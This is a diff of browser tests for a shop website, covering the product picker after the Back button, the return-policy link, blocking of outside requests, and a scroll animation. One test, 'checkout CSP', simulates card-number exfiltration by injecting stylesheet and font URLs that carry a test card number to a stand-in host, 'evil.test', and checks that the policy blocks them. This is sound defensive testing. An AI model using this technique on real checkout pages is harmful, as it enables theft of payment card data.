@@ -506,16 +506,122 @@ test("form fields have a border you can see (3:1 against what is around them)", 
   await context.close();
 });
 
-// This test describes a bug that is not fixed yet (shop.js, Alex's code): after Back, the page keeps the
-// radio the visitor picked but not the price, photo or the grayed-out Brown. Remove `todo` once it is fixed.
-test("shop: the page matches the radios after the Back button", { todo: "waiting for the fix in shop.js" }, async () => {
-  const { page, context } = await newPage();
+// Back button on the shop page. The browser restores the radio the visitor picked but fires no "change"
+// event, so the price, photo and the grayed-out Brown must be set from the radios themselves (shop.js, syncPicker).
+test("shop: the page matches the radios after the Back button", async () => {
+  const { page, context, errors } = await newPage();
   await page.goto(url("shop"));
   await page.check('input[value="Carbon fiber"]');
   await page.goto(url("about"));
   await page.goBack();
   await page.waitForTimeout(400);
+  assert.strictEqual(await page.locator('input[value="Carbon fiber"]').isChecked(), true);
   assert.match(await page.innerText("#product-price"), /\$499\.00/);
   assert.strictEqual(await page.locator('input[value="Brown"]').isDisabled(), true);
+  assert.match(await page.getAttribute("#product-image", "src"), /carbon/);
+  await page.click('label:has(input[value="Gray"])');          // still works after coming back
+  assert.match(await page.getAttribute("#product-image", "src"), /carbon-gray/);
+  assert.deepStrictEqual(errors, []);
   await context.close();
+});
+
+test("shop: Brown and Carbon fiber never end up picked together", async () => {
+  const { page, context, errors } = await newPage();
+  await page.goto(url("shop"));
+  await page.click('label:has(input[value="Brown"])');
+  assert.match(await page.innerText("#product-price"), /\$399\.00/);
+  await page.check('input[value="Carbon fiber"]');
+  assert.strictEqual(await page.locator('input[value="Black"]').isChecked(), true, "Brown must fall back to Black");
+  assert.match(await page.innerText("#product-price"), /\$499\.00/);
+  await page.check('input[value="Leather"]');
+  assert.strictEqual(await page.locator('input[value="Brown"]').isDisabled(), false, "Brown comes back with Leather");
+  assert.deepStrictEqual(errors, []);
+  await context.close();
+});
+
+// ---------- 10. Return policy ----------
+test("every page's footer links to the return policy PDF, and the file is a real PDF", () => {
+  for (const name of PAGES.concat("404")) {
+    const html = fs.readFileSync(path.join(ROOT, name + ".html"), "utf8");
+    assert.match(html, /href="\/?return-policy\.pdf"/, name + ": no return policy link in the footer");
+  }
+  const bytes = fs.readFileSync(path.join(ROOT, "return-policy.pdf"));
+  assert.strictEqual(bytes.subarray(0, 5).toString(), "%PDF-", "return-policy.pdf is not a PDF");
+});
+
+// ---------- 11. Redesign (Dec 2026) ----------
+test("no page asks another website for anything (the font is our own file now)", async () => {
+  for (const name of ALL_PAGES) {
+    const context = await browser.newContext({ viewport: { width: 1280, height: 900 } });
+    const outside = [];
+    await context.route(/^https?:/, (route) => { outside.push(route.request().url()); route.abort(); });
+    const page = await context.newPage();
+    await page.goto(url(name));
+    assert.ok(await page.evaluate(() => document.fonts.load("16px Inter").then((f) => f.length > 0)), name + ": Inter did not load");
+    assert.deepStrictEqual(outside, [], name);
+    await context.close();
+  }
+});
+
+test("checkout CSP: a stylesheet or font address can't carry a card number to another site", async () => {
+  const context = await browser.newContext();
+  const leaked = [];
+  await context.route(/^https?:/, (route) => { leaked.push(route.request().url()); route.abort(); });
+  const page = await context.newPage();
+  await page.goto(url("checkout"));
+  await page.evaluate(() => {
+    for (const host of ["fonts.googleapis.com", "evil.test"]) {
+      const link = document.createElement("link");
+      link.rel = "stylesheet";
+      link.href = "https://" + host + "/css2?family=C4242424242424242";
+      document.head.appendChild(link);
+    }
+    new FontFace("X", "url(https://fonts.gstatic.com/4242)").load().catch(() => {});
+  });
+  await page.waitForTimeout(400);
+  assert.deepStrictEqual(leaked, []);
+  await context.close();
+});
+
+test("home fold: scrolling moves through the pictures and the steps", async () => {
+  const { page, context, errors } = await newPage(1280);
+  await page.goto(url("index"));
+  const active = () => page.locator("#fold-steps li.is-active h3").innerText();
+  const scrollThrough = async (part) => {
+    await page.evaluate((p) => {
+      const fold = document.getElementById("fold");
+      window.scrollTo(0, fold.offsetTop + (fold.offsetHeight - window.innerHeight) * p);
+    }, part);
+    await page.waitForTimeout(500);
+  };
+  await scrollThrough(0.02);
+  await page.waitForSelector("#fold-canvas:not([hidden])");
+  assert.strictEqual(await active(), "Open");
+  await scrollThrough(0.35);
+  assert.strictEqual(await active(), "First fold");
+  await scrollThrough(0.65);
+  assert.strictEqual(await active(), "Second fold");
+  await scrollThrough(1);
+  assert.strictEqual(await active(), "Strap it");
+  assert.deepStrictEqual(errors, []);
+  await context.close();
+});
+
+test("home fold: with reduced motion it is a normal section with one picture", async () => {
+  const context = await browser.newContext({ viewport: { width: 1280, height: 900 }, reducedMotion: "reduce" });
+  const page = await context.newPage();
+  await page.goto(url("index"));
+  assert.ok(await page.evaluate(() => document.getElementById("fold").offsetHeight < window.innerHeight * 1.5));
+  assert.ok(await page.locator("#fold-canvas").isHidden());
+  assert.strictEqual(await page.locator("#fold-steps li:visible").count(), 4);
+  await context.close();
+});
+
+test("every picture the scripts use is really there", () => {
+  const names = ["shop.js", "cart-page.js"].map((f) => fs.readFileSync(path.join(ROOT, "js", f), "utf8")).join("\n");
+  const files = [...names.matchAll(/images\/products\/[a-z-]+\.webp/g)].map((m) => m[0]);
+  for (const m of names.matchAll(/"PF-[A-Z-]+": "([a-z-]+)"/g)) files.push("images/products/" + m[1] + ".webp");
+  for (let i = 0; i < 48; i++) files.push("images/fold/" + String(i).padStart(2, "0") + ".webp");
+  assert.ok(files.length > 55);
+  assert.deepStrictEqual(files.filter((f) => !fs.existsSync(path.join(ROOT, f))), []);
 });
